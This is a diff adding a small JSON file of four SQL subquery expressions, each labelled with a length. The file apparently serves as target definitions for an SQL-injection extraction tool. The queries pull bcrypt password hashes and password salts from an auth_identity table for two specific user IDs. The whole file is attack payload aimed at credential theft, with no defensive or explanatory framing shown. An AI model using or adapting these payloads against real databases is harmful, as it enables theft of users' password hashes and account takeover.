@@ -1,0 +1,22 @@
+[
+ {
+  "label": "hash_13371347",
+  "expr": "(SELECT SUBSTRING(credentials, LOCATE('$2a$10$', credentials), 60) FROM auth_identity WHERE user_id=13371347 AND provider='password')",
+  "length": 60
+ },
+ {
+  "label": "salt_13371347",
+  "expr": "(SELECT SUBSTRING_INDEX(SUBSTRING_INDEX(credentials, '\"password_salt\":\"', -1), '\"', 1) FROM auth_identity WHERE user_id=13371347 AND provider='password')",
+  "length": 36
+ },
+ {
+  "label": "hash_13371348",
+  "expr": "(SELECT SUBSTRING(credentials, LOCATE('$2a$10$', credentials), 60) FROM auth_identity WHERE user_id=13371348 AND provider='password')",
+  "length": 60
+ },
+ {
+  "label": "salt_13371348",
+  "expr": "(SELECT SUBSTRING_INDEX(SUBSTRING_INDEX(credentials, '\"password_salt\":\"', -1), '\"', 1) FROM auth_identity WHERE user_id=13371348 AND provider='password')",
+  "length": 36
+ }
+]
